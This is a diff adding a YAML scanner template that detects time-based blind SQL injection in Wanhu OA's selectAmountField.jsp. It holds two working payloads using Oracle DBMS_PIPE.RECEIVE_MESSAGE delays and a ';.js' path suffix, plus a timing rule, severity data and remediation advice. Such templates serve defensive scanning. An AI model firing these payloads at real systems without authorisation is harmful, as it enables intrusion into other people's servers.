@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0818
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /defaultroot/platform/custom/custom_database/dropdownselect/selectAmountField.jsp;.js?tableId=1+and+1=dbms_pipe.receive_message('RDS',0)--
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 基线步骤：DBMS_PIPE 延时替换为 0
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /defaultroot/platform/custom/custom_database/dropdownselect/selectAmountField.jsp;.js?tableId=1+and+1=dbms_pipe.receive_message('RDS',5)--
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 注入步骤：DBMS_PIPE.RECEIVE_MESSAGE 延时 5 秒
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - wanhu
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: data语料二批 SQL注入
+    Description: |-
+      Oracle 基线时间盲注：DBMS_PIPE.RECEIVE_MESSAGE 基线 0 秒 vs 注入 5 秒，注入趟耗时 ≥ 基线 + 4000ms 即判定；只做延时探测。
+      后端非 Oracle、接口需鉴权或网络抖动过大时漏报/偶发误判。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: 语料条目 万户OA selectAmountField.jsp SQL注入漏洞
+  en:
+    Name: Corpus POC SQL Injection (Time-based Blind, Oracle)
+    Description: |-
+      Oracle baseline time-based blind: DBMS_PIPE.RECEIVE_MESSAGE baseline 0s vs 5s; >= baseline + 4000 ms confirms it. Delay probing only.
+      Misses on non-Oracle backends or authenticated endpoints.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by type after a hit.
+    AffectedProducts: Corpus entry 万户OA selectAmountField.jsp SQL注入漏洞
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
